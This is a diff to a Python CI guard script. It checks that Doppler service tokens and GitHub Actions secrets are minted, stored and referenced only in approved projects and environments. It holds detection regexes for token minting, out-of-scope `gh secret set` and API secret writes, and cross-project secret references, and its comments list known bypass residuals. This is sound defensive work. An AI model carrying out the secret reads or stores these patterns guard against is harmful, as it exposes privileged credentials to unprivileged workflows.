+# the same bypass the block parser cannot see. G7_DC_SEED and g7_bad_gha are defined there so
+# that loop feeds this row's bucket; G7_GHA stays here next to the limbs that match on it.
+G7_GHA = re.compile(r"^github_(?:actions|dependabot|codespaces)_(?:(?:environment|organization|user)_)?(?:secret|variable)$")
+g7_narrow_files = {rel for rel, kind, typ, _nm, b in g7_blocks
+                   if kind == "resource" and typ == "doppler_project"
+                   and re.search(r'^\s*name\s*=\s*"(?:%s)"\s*(?:(?:#|//).*)?$' % "|".join(G7_PROJECTS), b, re.M)}
+g7_bad_gha += ["%s resource %s.%s (declared in a narrow-project file)" % (rel, typ, nm)
+               for rel, kind, typ, nm, _b in g7_blocks
+               if kind == "resource" and rel in g7_narrow_files and G7_GHA.match(typ)]
+g7_bad_gha += ["%s resource %s.%s (references a narrow carrier surface)" % (rel, typ, nm)
+               for rel, kind, typ, nm, b in g7_blocks
+               if kind == "resource" and rel not in g7_narrow_files
+               and G7_GHA.match(typ) and (G7_DC_SEED.search(b) or G7_SSH_SEED.search(b))]
+check("G7c2: no .tf file declaring a narrow D11 project (%s) "
+      "also declares a github_actions_* / github_dependabot_* / github_codespaces_* secret or "
+      "variable resource at any scope (repo, environment, organization, user), no such resource "
+      "in ANY scanned .tf file names a narrow carrier surface (deploy-channel / deploy_channel / "
+      "DOPPLER_TOKEN_DEPLOY_CHANNEL / ssh-bridge / ssh_bridge / DOPPLER_TOKEN_SSH_BRIDGE), and no "
+      ".tf.json co-declares the family type and that surface "
+      "-- a TF-written secret lands in Tier-A-readable state and bypasses the operator mint "
+      "[%d narrow files]" % (G7_NAMES, len(g7_narrow_files)),
+      bool(g7_narrow_files) and not g7_bad_gha,
+      "files=%s bad=%s" % (sorted(g7_narrow_files), g7_bad_gha[:5]))
 
 G7_MINT = re.compile(r"\bdoppler\b[^\n]*?\b(?:configs[ \t]+tokens|service-tokens)\b[^\n]*?\bcreate\b")
 G7_REST_MINT = re.compile(r"api\.doppler\.com/v3/configs/config/tokens")
@@ -1898,21 +2459,23 @@ for where, b in g6_bodies:
     for line in CONT.sub(" ", b).split("\n"):
         if re.match(r"\s*#", line):
             continue
-        if G7_REST_MINT.search(line) and "soleur-infra-app" in line:
+        if G7_REST_MINT.search(line) and any(p in line for p in G7_PROJECTS):
             g7_bad_d.append(where)
         if G7_MINT.search(line):
             # a literal project (quoted or not, on either side of the verb), or a project the guard cannot name
             vals = re.findall(r"(?:^|\s)(?:-p|--project)(?:[= ]+|(?=\S))[\"']?([^\s\"']+)", line) \
                 + re.findall(r"DOPPLER_PROJECT=[\"']?([^\s\"']+)", line)
-            if "soleur-infra-app" in line or any(v.startswith("$") for v in vals):
+            if any(p in line for p in G7_PROJECTS) or any(v.startswith("$") for v in vals):
                 g7_bad_d.append(where)
 # The bootstrap script that mints the read token is the one place a token is stored. It must store
 # it only at ENVIRONMENT level: a repository-level secret is reachable from any branch's workflow. Scripts are
 # found by their literal (archived ones included: archiving the spec directory must not retire the guard).
-g7_scripts = [f for f in sorted(glob.glob(os.path.join(REPO, "knowledge-base", "project", "specs", "**", "bootstrap.sh"), recursive=True))
-              if "soleur-infra-app" in open(f, encoding="utf-8", errors="replace").read()]
+g7_scripts = [f for f in sorted(
+                  glob.glob(os.path.join(REPO, "knowledge-base", "project", "specs", "**", "bootstrap.sh"), recursive=True)
+                  + glob.glob(os.path.join(REPO, "apps", "web-platform", "infra", "scripts", "*-bootstrap.sh")))
+              if any(p in open(f, encoding="utf-8", errors="replace").read() for p in G7_PROJECTS)]
 G7_STORE = re.compile(r"\bgh\s+secret\s+set\b")
-G7_ENV_OK = re.compile(r"(?:^|\s)(?:--env|-e)[ =]+[\"']?(?:infra-privileged|\$\{?GH_ENVIRONMENT\}?)[\"']?(?:\s|$)")
+G7_ENV_OK = re.compile(r"(?:^|\s)(?:--env|-e)[ =]+[\"']?(?:infra-privileged|deploy-channel|inngest-cutover|ssh-bridge|web-platform-infra-apply|workspaces-luks-cutover|\$\{?GH_ENVIRONMENT\}?)[\"']?(?:\s|$)")
 G7_OTHER_STORE = re.compile(r"\bsoleur_op_gh_secret_set\b|\bgh\s+variable\s+set\b|\bgh\s+api\b[^\n]*(?:-X|--method)[ =]+PUT\b[^\n]*(?:actions|dependabot)/secrets")
 for f in g7_scripts:
     src = open(f, encoding="utf-8", errors="replace").read()
@@ -1922,14 +2485,15 @@ for f in g7_scripts:
         if re.match(r"\s*#", code):
             continue
         if G7_STORE.search(code) and not G7_ENV_OK.search(code):
-            g7_bad_d.append("%s:%d gh secret set without --env infra-privileged" % (rel, i))
+            g7_bad_d.append("%s:%d gh secret set without --env <a Tier-B env>" % (rel, i))
         if G7_OTHER_STORE.search(code):
             g7_bad_d.append("%s:%d a store that is not an environment-level `gh secret set --env`" % (rel, i))
-    if re.search(r"\$\{?GH_ENVIRONMENT\}?", src) and not re.search(r'^GH_ENVIRONMENT="infra-privileged"\s*$', src, re.M):
-        g7_bad_d.append("%s: GH_ENVIRONMENT is not pinned to infra-privileged" % rel)
-check("G7d: no workflow, action or reachable script mints a Doppler token on soleur-infra-app (a quoted, "
-      "variable or flag-first project included), and the bootstrap script stores it only with "
-      "`gh secret set --env infra-privileged` [%d bootstrap script(s)]" % len(g7_scripts),
+    if re.search(r"\$\{?GH_ENVIRONMENT\}?", src) and not re.search(r'^GH_ENVIRONMENT="(?:infra-privileged|deploy-channel|inngest-cutover|ssh-bridge|web-platform-infra-apply|workspaces-luks-cutover)"\s*$', src, re.M):
+        g7_bad_d.append("%s: GH_ENVIRONMENT is not pinned to a Tier-B environment" % rel)
+check("G7d: no workflow, action or reachable script mints a Doppler token on a narrow D11 project "
+      "(%s; a quoted, variable or flag-first project included), "
+      "and the bootstrap script stores it only with `gh secret set --env <Tier-B env>` "
+      "[%d bootstrap script(s)]" % (G7_NAMES, len(g7_scripts)),
       not g7_bad_d and (len(g7_scripts) >= 1 or not CHECK_GIT), "scripts=%d bad=%s" % (len(g7_scripts), sorted(set(g7_bad_d))[:5]))
 
 # G6e / G6m -- a Tier-B job's plan and its logs stay private. The saved plan carries every variable
@@ -1978,12 +2542,61 @@ g6_bad_n = sorted({rel for rel, t in g6_scan if G6_XREF.search(t)})
 check("G6n: no workflow, action, reachable script, .tf, .tmpl or cloud-init file carries a Doppler "
       "reference `${soleur-github-app.` [%d files scanned]" % len(g6_scan), not g6_bad_n, g6_bad_n[:5])
 
-# G7e -- no Doppler cross-project reference to the soleur-infra-app project (`${soleur-infra-app.prd.X}`): a reference
-# resolves with the READER's permissions, which would copy the App key into a project a branch-reachable token reads.
-G7_XREF = re.compile(r"\$\$?\{\s*soleur-infra-app\.")
+# G7e -- no Doppler cross-project reference to a narrow D11 project (`${soleur-infra-app.prd.X}`,
+# `${soleur-deploy-channel.prd.X}`): a reference resolves with the READER's permissions, which would copy
+# the value into a project a branch-reachable token reads.
+# The broad carrier joins this scan ONLY (#12158): G7c, G7d and G7k read G7_PROJECTS and hold narrow-project properties.
+G7E_PROJECTS = G7_PROJECTS + ("soleur-infra-privileged",)
+G7_XREF = re.compile(r"\$\$?\{\s*(?:%s)\." % "|".join(G7E_PROJECTS))
 g7_bad_e = sorted({rel for rel, t in g6_scan if G7_XREF.search(t)})
 check("G7e: no workflow, action, reachable script, .tf, .tmpl or cloud-init file carries a Doppler reference "
-      "`${soleur-infra-app.` [%d files scanned]" % len(g6_scan), not g7_bad_e, g7_bad_e[:5])
+      "%s [%d files scanned]" % (" or ".join("`${%s.`" % p for p in G7E_PROJECTS), len(g6_scan)),
+      not g7_bad_e, g7_bad_e[:5])
+
+# G7k (#13623-A, ADR-241 D11) -- a narrow D11 project and its environment cannot be destroyed by a plan. Each
+# G7 project, resolved ON ITS OWN by g7_resolve (so a renamed label or an environment alias stays a member), must
+# resolve at least one doppler_project and at least one doppler_environment, and every such member must carry
+# `prevent_destroy = true` inside its own `lifecycle` block (a whole-line comment is not HCL: g6_code drops it).
+# Per-project PRESENCE, not a total count and not an exact set: a second, protected environment stays GREEN, and
+# deleting one project's environment cannot hide behind another project's extra one. doppler_project,
+# doppler_environment and (#13627 review) doppler_config are quantified over, read from scrubbed bodies (g7_scrub);
+# an environment or config whose `project` is not plain is refused; a github_repository_environment is out of scope.
+G7_LIFECYCLE_OPEN = re.compile(r'^[ \t]*lifecycle\s*\{', re.M)
+G7_PREVENT = re.compile(r'^\s*prevent_destroy\s*=\s*true\s*(?:(?:#|//).*)?$', re.M)
+g7_bad_k, g7_k_members = [], 0
+# (#13627 review) An environment or config whose `project` is a variable, a local or a module output cannot
+# be resolved to a project, so it could join a G7 project unseen: refused repo-wide (all are plain today).
+for rel, kind, typ, nm, b in g7_blocks:
+    if kind == "resource" and typ in ("doppler_environment", "doppler_config"):
+        # The SCRUBBED body: a heredoc line `project = "x"` above the real one cannot answer for it.
+        pm = re.search(r"^\s*project\s*=\s*(.+?)\s*(?:(?:#|//).*)?$", g7_code.get((rel, typ, nm), b), re.M)
+        if not pm or not G7_PLAIN_PROJECT.match(pm.group(1)):
+            g7_bad_k.append("%s %s.%s project is not a literal or a Doppler resource reference" % (rel, typ, nm))
+# (#13719) G7k also covers soleur-github-app: built like the G7 projects and holding the only copy of the live
+# runtime App key, but its shape differs from the narrow-D11 rows (G7c/G7d/G7e), so it joins G7k alone.
+G7K_PROJECTS = G7_PROJECTS + ("soleur-github-app",)
+for p in G7K_PROJECTS:
+    p_res = g7_resolve((p,))
+    p_mem = [(rel, typ, nm, b) for rel, kind, typ, nm, b in g7_blocks
+             if kind == "resource" and typ in ("doppler_project", "doppler_environment", "doppler_config")
+             and "%s.%s" % (typ, nm) in p_res]
+    for need in ("doppler_project", "doppler_environment"):
+        if not any(typ == need for _rel, typ, _nm, _b in p_mem):
+            g7_bad_k.append("%s resolves no %s" % (p, need))
+    for rel, typ, nm, b in p_mem:
+        g7_k_members += 1
+        cb = g7_code.get((rel, typ, nm), b)
+        # A brace the scrub cannot see (a quote nested in `${...}`) would carry this body into the next
+        # top-level block and borrow its lifecycle. A body holding a column-0 top-level keyword has done that.
+        if re.search(r"^(?:resource|data|module|locals|variable|output|provider|terraform|import|moved|removed)\b", cb, re.M):
+            g7_bad_k.append("%s %s.%s (%s) body runs into the next top-level block" % (rel, typ, nm, p))
+            continue
+        if not any(G7_PREVENT.search(lb) for _m, lb in block_bodies(cb, G7_LIFECYCLE_OPEN)):
+            g7_bad_k.append("%s %s.%s (%s) has no lifecycle { prevent_destroy = true }" % (rel, typ, nm, p))
+check("G7k: every narrow D11 project (%s) resolves at least one doppler_project and one doppler_environment, "
+      "each resolved project/environment/config carries lifecycle { prevent_destroy = true }, and no environment "
+      "or config names its project through a variable or local [%d members]" % (", ".join(G7K_PROJECTS), g7_k_members),
+      not g7_bad_k, g7_bad_k[:5])
 
 # G7f (#9321, ADR-241 D11) -- every call of the App-token composite is exactly ONE of two source shapes, and the
 # composite itself offers nothing else:
@@ -2013,6 +2626,10 @@ check("G7e: no workflow, action, reachable script, .tf, .tmpl or cloud-init file
 # 3 -> 4 (2026-10-11, #9454 item 4, ADR-285): weakness-miner.yml::open-pr, the third narrow-shape caller
 # (the fourth overall; apply-github-infra.yml is the broad one). Unlike the two release jobs it
 # authors the weekly digest PR as the App.
+# 4 -> 5 (2026-12-03, #13445): scheduled-terraform-drift.yml::drift-check, the fourth narrow-shape caller
+# (infra/github leg only, administration:read on soleur) for the read-only Actions event policy --check.
+# 5 -> 4 (2026-12-04, #13457 / #13520): scheduled-terraform-drift.yml::drift-check no longer mints (its admin-scoped Actions event policy probe was removed; the CLA outcome check uses GITHUB_TOKEN with actions: read).
+# 4 -> 5 (2026-12-12, #12867 J-b2, R13): jump-drain-keeper.yml::keep-drain, narrow-shape caller (contents:write, pull_requests:write on soleur) to run `gh pr update-branch` on the standby jump-drain PR while local.jump_holder == bastion.
 G7F_COMP_REL = "actions/mint-infra-app-token/action.yml"
 G7F_NARROW, G7F_BROAD = "soleur-infra-app", "soleur-infra-privileged"
 G7F_NARROW_TOK, G7F_BROAD_TOK = "DOPPLER_TOKEN_INFRA_APP", "DOPPLER_TOKEN_INFRA_PRIVILEGED"
@@ -2112,9 +2729,13 @@ for rel, (doc, text) in sorted(docs.items()):
     for _job, body in step_sites(doc):
         if any(True for _l, _m in cmd_sites(body, G7F_APP_READ)):
             g7f_fail("outside-read", "%s reads an App value with doppler secrets get outside the composite" % rel)
+# 2026-12-12 (#14052, ADR-347): 5th caller added — workflows/scheduled-provider-skills-sync.yml::open-pr
+# (narrow soleur-infra-app token in environment: infra-privileged; isolated from unprivileged check job).
+# 2026-12-12 (#12867 J-b2, R13): 6th caller added — workflows/jump-drain-keeper.yml::keep
+# (narrow soleur-infra-app token in environment: infra-privileged; updates J-c branch only).
 g7f_n = len(g7f_callers)
-if CHECK_GIT and g7f_n != 4:
-    g7f_fail("caller-count", "%d callers, the live tree has exactly 4 (a fifth is a deliberate, dated edit here)" % g7f_n)
+if CHECK_GIT and g7f_n != 6:
+    g7f_fail("caller-count", "%d callers, the live tree has exactly 6 (a seventh is a deliberate, dated edit here)" % g7f_n)
 elif g7f_n < 1:
     g7f_fail("caller-count", "no caller of the composite was scanned")
 check("G7f: every mint-infra-app-token call is the narrow shape (no doppler-project, secrets.%s) or the loader-job broad "
@@ -2123,6 +2744,118 @@ check("G7f: every mint-infra-app-token call is the narrow shape (no doppler-proj
       % (G7F_NARROW_TOK, G7F_BROAD, G7F_BROAD_TOK, G7F_NARROW, g7f_n, "found" if g7f_comp is not None else "missing"),
       not g7f_bad,
       "clauses=%s callers=%s bad=%s" % (sorted({b[1:b.index("]")] for b in g7f_bad}), sorted(g7f_callers), sorted(set(g7f_bad))[:4]))
+
+# G7i (#9294, ADR-241 D11) -- the infra-credentials loader's NARROW arm, one clause per property:
+#   allow-list       `doppler-project` admits exactly {soleur-infra-privileged, soleur-deploy-channel}
+#                    plus a `*` arm that exits non-zero, so an attacker-chosen or typo'd project name
+#                    is refused before any Doppler call;
+#   empty-token      the narrow arm's first act is `-z "${DP_DEPLOY_CHANNEL:-}"` -> the shared
+#                    no_credential_source verdict and `exit 1`, BEFORE the download line;
+#   no-download      the arm makes a `doppler secrets download` at all;
+#   read-shape       that read names `-p soleur-deploy-channel -c prd` explicitly;
+#   argv-totality    EVERY `doppler` invocation inside the arm names
+#                    `-p soleur-deploy-channel -c prd` -- a second call pointed at another project
+#                    or config is a reach the presence check alone would never see. The site
+#                    regex is `doppler` + whitespace, ANY subcommand: a verb-less
+#                    `doppler secrets -p <other> -c <other>` is still a real read the old
+#                    verb-anchored pattern never counted. The `doppler-project` /
+#                    `doppler-token-*` input names cannot false-match -- a hyphen is not
+#                    whitespace, and cmd_sites' command-position plus print/echo carve-outs
+#                    keep prose and printed instructions out. DOCUMENTED RESIDUAL:
+#                    wrapper-prefixed invocations (`env`, `command`, `exec`, `nice`, `time`,
+#                    `sudo` ahead of `doppler`), a quoted or escaped `doppler` token, an
+#                    interpreter-fed heredoc body, env-name indirection (`environment = var.x`)
+#                    and the long-flag `--project`/`--config` spellings are all out of window
+#                    -- the last two fail CLOSED (a false-red on a compliant call is the safe
+#                    direction); the wrappers, quoting and heredoc bodies fail open and stay a
+#                    residual of the census spelling;
+#   no-prd_terraform the arm names no prd_terraform at all -- a read there is the reach the
+#                    move removes;
+#   arm-totality     the arm keeps its terminal `emit source "tier_b_deploy_channel"`. The
+#                    extractor counts line-initial `if`/`fi`, so a `fi` inside a heredoc or a
+#                    multi-line string mid-arm would truncate the arm silently and blind the
+#                    limbs above -- the arm is ours and carries the invariant that it contains
+#                    NO line-initial `if`/`fi` inside strings or heredocs; this clause is what
+#                    fails LOUD if that invariant is ever violated.
+# The loader's own suite (infra-credentials.test.sh rows dc1-dc9) drives these behaviourally; this row
+# pins the STRUCTURE so a refactor cannot drop a limb silently. `if`/`fi` depth counting delimits the
+# arm; comments are stripped first, so a mention in prose cannot satisfy or trip a clause.
+G7I_DOPPLER = re.compile(r"\bdoppler\s")
+g7i_bad = []
+_ld2 = docs.get(LOADER_REL)
+if _ld2 is None:
+    g7i_bad.append("[composite-missing] the loader %s was not found" % LOADER_REL)
+else:
+    _ldc = "\n".join(l for l in "\n".join(step_bodies(_ld2[0])).split("\n")
+                     if not l.lstrip().startswith("#"))
+    cm = re.search(r'case\s+"?\$(?:\{DP_PROJECT[^"}]*\}|PROJECT)"?\s+in\b(.*?)\besac\b', _ldc, re.S)
+    if cm is None:
+        g7i_bad.append("[allow-list] no `case` dispatch on the project variable found")
+    else:
+        alts = set()
+        for am in re.finditer(r'([A-Za-z0-9_-]+(?:\|[A-Za-z0-9_-]+)*)\)\s*;;', cm.group(1)):
+            alts |= set(am.group(1).split("|"))
+        if alts != {"soleur-infra-privileged", "soleur-deploy-channel"}:
+            g7i_bad.append("[allow-list] project alternatives are %s, not exactly the two" % sorted(alts))
+        sm = re.search(r'(^|\n)\s*\*\s*\)(.*?);;', cm.group(1), re.S)
+        if sm is None or "exit 1" not in sm.group(2):
+            g7i_bad.append("[allow-list] no `*` arm exiting non-zero")
+    ls = _ldc.split("\n")
+    # The arm is a BLOCK: its `if` line ends in `then`. A one-line `if …; then …; fi` that merely names the
+    # project in a compound test (#13623-B's pre-split `r2_tok` refusal) is not the arm, and taking it as the
+    # arm start lost the `fi` count. Fail-closed direction: an arm written on one line reds arm-missing.
+    si = next((i for i, l in enumerate(ls)
+               if re.match(r"\s*if\b", l) and "PROJECT" in l and '"soleur-deploy-channel"' in l
+               and re.search(r"\bthen\s*$", l)), None)
+    g7i_arm = ""
+    if si is None:
+        g7i_bad.append("[arm-missing] no arm selecting soleur-deploy-channel")
+    else:
+        depth, ei = 0, None
+        for i in range(si, len(ls)):
+            s = ls[i].lstrip()
+            # A one-line `if …; then …; fi` opens and closes on its own line (#13626's in-arm opt-in refusal):
+            # net zero, so it can neither end the arm early nor leave it unclosed.
+            if re.match(r"if\b", s) and not re.search(r"[;\s]fi\s*;?\s*$", s):
+                depth += 1
+            elif re.match(r"fi\b", s):
+                depth -= 1
+                if depth == 0:
+                    ei = i
+                    break
+        if ei is None:
+            g7i_bad.append("[arm-missing] the narrow arm's `fi` was not found")
+        else:
+            g7i_arm = "\n".join(ls[si:ei + 1])
+    if g7i_arm:
+        di = g7i_arm.find("doppler secrets download")
+        if di < 0:
+            g7i_bad.append("[no-download] the narrow arm makes no `doppler secrets download`")
+            pre = g7i_arm
+        else:
+            pre = g7i_arm[:di]
+        if not (re.search(r'-z\s+"?\$\{DP_DEPLOY_CHANNEL:-\}"?', pre)
+                and "no_credential_source" in pre and "exit 1" in pre):
+            g7i_bad.append("[empty-token] no `-z DP_DEPLOY_CHANNEL` no_credential_source refusal before the first doppler call")
+        if "prd_terraform" in g7i_arm:
+            g7i_bad.append("[no-prd_terraform] the arm names prd_terraform")
+        if not (re.search(r"-p\s+soleur-deploy-channel\b", g7i_arm) and re.search(r"-c\s+prd\b", g7i_arm)):
+            g7i_bad.append("[read-shape] the arm does not read soleur-deploy-channel/prd explicitly")
+        for _line, _m in cmd_sites(g7i_arm, G7I_DOPPLER):
+            if not (re.search(r"-p\s+soleur-deploy-channel\b", _line)
+                    and re.search(r"-c\s+prd\b", _line)):
+                g7i_bad.append("[argv-totality] a doppler invocation inside the arm lacks "
+                               "`-p soleur-deploy-channel -c prd`: %s" % _line.strip()[:80])
+        if not re.search(r'emit\s+source\s+"?tier_b_deploy_channel', g7i_arm):
+            g7i_bad.append("[arm-totality] the arm lost its terminal `emit source "
+                           "\"tier_b_deploy_channel\"` -- a line-initial `fi` inside a string "
+                           "or heredoc truncated it, or the emit itself was dropped")
+check("G7i: the loader's narrow arm admits exactly {soleur-infra-privileged, soleur-deploy-channel} "
+      "before any Doppler call, refuses an empty deploy-channel token with the named "
+      "no_credential_source verdict first, points EVERY `doppler` invocation inside the arm "
+      "(any subcommand, verb-less forms included) at soleur-deploy-channel/prd, and never "
+      "reads prd_terraform (behavioural proof: infra-credentials.test.sh dc1-dc9)",
+      not g7i_bad, "clauses=%s" % sorted({b[1:b.index("]")] for b in g7i_bad}))
 
 # G6l -- the provider fact the state-residency argument rests on.
 g6_lock = os.path.join(REPO, G6_LOCK_REL)
@@ -2179,24 +2912,1241 @@ G6_OPTIN_EXPECTED = ({"workflows/apply-deploy-pipeline-fix.yml::apply",
                       "workflows/apply-web-platform-infra.yml::web_host_create",
                       "workflows/apply-web-platform-infra.yml::web_host_replace"}
                      if CHECK_GIT else {"workflows/tierb-apply.yml::apply"})
-g6_optin = set()
-for j in jobs:
-    for s in j.steps:
-        if "infra-credentials" in str(s.get("uses") or "") and \
-           str((s.get("with") or {}).get("github-app-runtime-token", "")).strip().lower() == "true":
-            g6_optin.add(j.id)
-check("G6q: exactly the delivering jobs opt in to the token (github-app-runtime-token: true) [%d opted in, %d expected]"
-      % (len(g6_optin), len(G6_OPTIN_EXPECTED)), g6_optin == G6_OPTIN_EXPECTED,
-      "missing=%s extra=%s" % (sorted(G6_OPTIN_EXPECTED - g6_optin), sorted(g6_optin - G6_OPTIN_EXPECTED)))
+# ONE loader identity for G6q, G8a and G8b (#13199 P3 review): any `uses:` whose `.github`-relative
+# target is the loader, however it is spelled -- local, `..`-spelled, or a remote
+# owner/repo/.github/...@ref pin (g7f_target normalises all three). G8b then requires the one
+# canonical spelling, so a variant is counted here AND refused there.
+G8_LOADER_TARGET, G8_LOADER_CANON = "actions/infra-credentials", "./.github/actions/infra-credentials"
+G8_OPTIN_KEYS = ("r2-account-tokens", "github-app-runtime-token", "doppler-token-tf", "doppler-token-r2-account-tokens",
+                 "inngest-flip-read-token")
+def is_loader(uses):
+    return g7f_target(uses) == G8_LOADER_TARGET
 
-# G6s -- the verifier-side identity pin on the verify whose rc 0 hands out the key (CTO ruling (b)).
+def raw_steps(j):
+    jobs_ = raw_doc(j.rel, j.wtext).get("jobs")
+    body = jobs_.get(j.name) if isinstance(jobs_, dict) else None
+    st_ = body.get("steps") if isinstance(body, dict) else None
+    return [x for x in (st_ or []) if isinstance(x, dict)]
+
+# The OPT-IN WALKER, shared by G6q and G8a (#13199 P3, S2). A loader step counts as opted in to
+# <key> whenever the key is PRESENT and its RAW value is anything other than the literal `false`: a
+# literal-`true`-only count is blind to an `${{ ... }}` expression that evaluates to "true" at run
+# time. Values are compared by EXACT string (no strip, no bool coercion) against an expected
+# (job -> value) map, so an expression where `true` belongs, a `yes`, or a `' true'` reds as well.
+# INPUT NAMES ARE CASE-INSENSITIVE (#12158 review SE-1): the Actions runner builds step inputs in an
+# OrdinalIgnoreCase dictionary and `${{ inputs.X }}` resolves case-insensitively, so `Inngest-Flip-Read-Token: true`
+# opts a job in exactly as `inngest-flip-read-token: true` does. with_ci() is the ONE case-folded `with:`/`inputs:`
+# key VALUE reader for every loader-input row (G1j legacy fallback, G6q, G8a, G8c, G8k via loader_optins, and G8b's
+# opt-in-to-a-non-loader check). ci_key() and with_ci() are defined above G1j, which runs first, with the SEC-9
+# note on why the fold is .upper(). G8b refuses any loader `with:` key that is not byte-equal to an input the loader
+# declares, with no fold at all, so a spelling this fold misses (U+212A) is still refused. Two case variants on one step
+# (`x: false` + `X: true`) collapse to their joined values, which is never a mapped value, so they red.
+def loader_optins(key):
+    got = {}
+    for j in jobs:
+        for st in raw_steps(j):
+            if not is_loader(st.get("uses")):
+                continue
+            vals = ["" if x is None else str(x) for x in with_ci(st.get("with"), key)]
+            if not vals or all(v == "false" for v in vals):
+                continue
+            got[j.id] = vals[0] if len(vals) == 1 else "|".join(vals)
+    return got
+
+def optin_diff(got, want):
+    return "missing=%s extra=%s wrong-value=%s" % (
+        sorted(set(want) - set(got)), sorted(set(got) - set(want)),
+        sorted("%s=%s" % (k, got[k]) for k in got if k in want and got[k] != want[k]))
+
+G6_OPTIN_MAP = {k: "true" for k in G6_OPTIN_EXPECTED}
+g6_optin = loader_optins("github-app-runtime-token")
+check("G6q: exactly the delivering jobs opt in to the token (github-app-runtime-token: true; any value but the "
+      "literal false counts) [%d opted in, %d expected]" % (len(g6_optin), len(G6_OPTIN_EXPECTED)),
+      g6_optin == G6_OPTIN_MAP, optin_diff(g6_optin, G6_OPTIN_MAP))
+
+# G8a (#13199 P3) -- the EXACT set of jobs that opt in to the two account-wide R2 tokens, with the
+# exact value each carries. The drift job opts in only on its web-root leg, by exactly this
+# expression; its matrix must still list that leg, or a renamed directory leaves an opt-in that
+# never fires (and the web leg's R2 refresh 401s). To add a job: the `with:` line on its loader
+# step AND this map, in the same PR (runbook infra-credential-tiers-8209.md, "R2 account tokens").
+R2_DRIFT_EXPR = "${{ matrix.directory == 'apps/web-platform/infra' }}"
+R2_OPTIN_EXPECTED = ({"workflows/apply-web-platform-infra.yml::apply": "true",
+                      "workflows/apply-deploy-pipeline-fix.yml::apply": "true",
+                      "workflows/scheduled-terraform-drift.yml::drift-check": R2_DRIFT_EXPR}
+                     if CHECK_GIT else
+                     {"workflows/tierb-apply.yml::apply": "true",
+                      "workflows/tierb-drift.yml::drift-check": R2_DRIFT_EXPR})
+r2_optin = loader_optins("r2-account-tokens")
+g8a_bad = []
+for jid, v in sorted(r2_optin.items()):
+    if v != R2_DRIFT_EXPR:
+        continue
+    jb = next((j for j in jobs if j.id == jid), None)
+    strat = jb.body.get("strategy") if jb else None
+    mat = strat.get("matrix") if isinstance(strat, dict) else None
+    dirs = mat.get("directory") if isinstance(mat, dict) else None
+    flat = [str(d) for d in dirs] if isinstance(dirs, list) else []
+    if "apps/web-platform/infra" not in flat:
+        g8a_bad.append("%s: matrix.directory does not list apps/web-platform/infra" % jid)
+check("G8a: exactly the R2-managing jobs opt in to r2-account-tokens, each with its exact value, and the drift "
+      "job's matrix still lists the web root [%d opted in, %d expected]" % (len(r2_optin), len(R2_OPTIN_EXPECTED)),
+      r2_optin == R2_OPTIN_EXPECTED and not g8a_bad,
+      "%s %s" % (optin_diff(r2_optin, R2_OPTIN_EXPECTED), g8a_bad))
+
+# ── G8c / G8d / G8e / G8g (#13626, #13623-B) ──────────────────────────────────────
+# DOPPLER_TOKEN_TF is WITHHELD by the loader unless a job opts in with `doppler-token-tf` (#13626). A
+# withhold is a fail-closed gate, so it needs a REVERSE census as well as an exact map: G8c pins the
+# reviewed map, G8d derives the needs set from the tree and asserts the two are equal, so neither can
+# move alone (learning 2026-12-01-a-fail-closed-gate-must-census-the-callers-that-can-never-satisfy-it).
+# The stand-in literal is READ from the loader's `readonly DTF_STANDIN='...'` line, never copied here (pattern
+# P2): a census-own copy let the loader's literal change while every reader still refused the old one. G8g reds
+# unless exactly one such line exists.
+_dtf_loader = docs.get(LOADER_REL)
+DTF_STANDIN_LINES = re.findall(r"readonly DTF_STANDIN='([^']+)'", _dtf_loader[1]) if _dtf_loader else []
+DTF_STANDIN = DTF_STANDIN_LINES[0] if len(DTF_STANDIN_LINES) == 1 else None
+DTF_NAME_RE = re.compile(r"(?<![A-Za-z0-9_])(?:DOPPLER_TOKEN_TF|TF_VAR_doppler_token_tf)(?![A-Za-z0-9_])")
+# The ONE read predicate, shared by G8d's shell scan and G8g (structural F2, quality F8). A READ is a `$NAME` /
+# `${NAME` expansion or a `${{ env.NAME }}` expression; a bare name (a message string, an allow-list, a
+# --preserve-env list) is NOT one, so a refusal sentence naming the token cannot mark every caller of the script
+# that prints it as needing the token. `${!NAME*}` (a NAME listing) is not a read either. G8d's step `env:`/`if:`
+# limb keeps DTF_NAME_RE: there a bare name is an expression operand. RESIDUAL: an indirect read (`printenv
+# NAME`, `${!var}` with var=NAME) is not seen.
+_DTF_NAMES = r"(?:DOPPLER_TOKEN_TF|TF_VAR_doppler_token_tf)"
+DTF_READ_RE = re.compile(r"\$\{?%s(?![A-Za-z0-9_])|\$\{\{\s*env\.%s\s*\}\}" % (_DTF_NAMES, _DTF_NAMES))
+DTF_PROVIDER = re.compile(r"\bdoppler_token\s*=\s*var\.doppler_token_tf\b")
+# D4: a job NEEDS the token iff it runs one of these on a doppler-provider root (whatever its -target
+# list: every root variable resolves before -target pruning), or a run step / invoked or sourced script
+# reads either name. `output`, `state`, `init`, `validate`, `fmt` and `show` read no provider config.
+# `console` was measured on Terraform 1.17.2 (2026-12-08, scratch root with `provider "doppler" {
+# doppler_token = var.doppler_token_tf }` and the variable unset): rc=0, the provider is not configured,
+# so it is not-needs.
+DTF_NEEDS_VERBS = {"plan", "apply", "destroy", "import", "refresh"}
+DTF_DREAD = re.compile(r"doppler-read\.sh[\"']?\s+(tf|tfapply)\b")
+DTF_CD = re.compile(r"(?:^|[;&|({]|\bthen\b|\bdo\b|\belse\b)\s*(?:cd|pushd)\s+([^\s;&|)]+)")
+DTF_SRC = re.compile(r"(?:^|[;&|({]|\bthen\b|\bdo\b|\belse\b)\s*(?:source|\.)\s+([^\s;&|)]*(?:/|\.sh)[^\s;&|)]*)")
+DTF_SH_TOKEN = re.compile(r"[^\s\"'`;|&()<>=,]+\.sh(?![\w.-])")
+DTF_ASSIGN = re.compile(r"^\s*(?:export\s+|readonly\s+|local\s+|declare\s+(?:-[a-zA-Z]+\s+)?)?([A-Za-z_][A-Za-z0-9_]*)=(\"[^\"`]*\"|'[^']*'|[^\s\"'`;|&()]*)\s*(?:#.*)?$")
+DTF_UNRES = "\x00"
+DTF_WS = "\x01"
+
+dtf_roots = sorted(r for r in tf_roots() if any(DTF_PROVIDER.search(read_tf(p)) for p in tf_files(r)))
+
+def dtf_dequote(line):
+    """Unquote every quoted WORD that holds no whitespace (`"$GITHUB_WORKSPACE/scripts/x.sh"`, `-chdir="$D"`),
+    so a quoted path or flag is read as code while a quoted sentence (operator prose) stays data for in_code.
+    A script's own directory (`$(dirname "$0")`, `$(cd "$(dirname "${BASH_SOURCE[0]}")" && pwd)`) is first
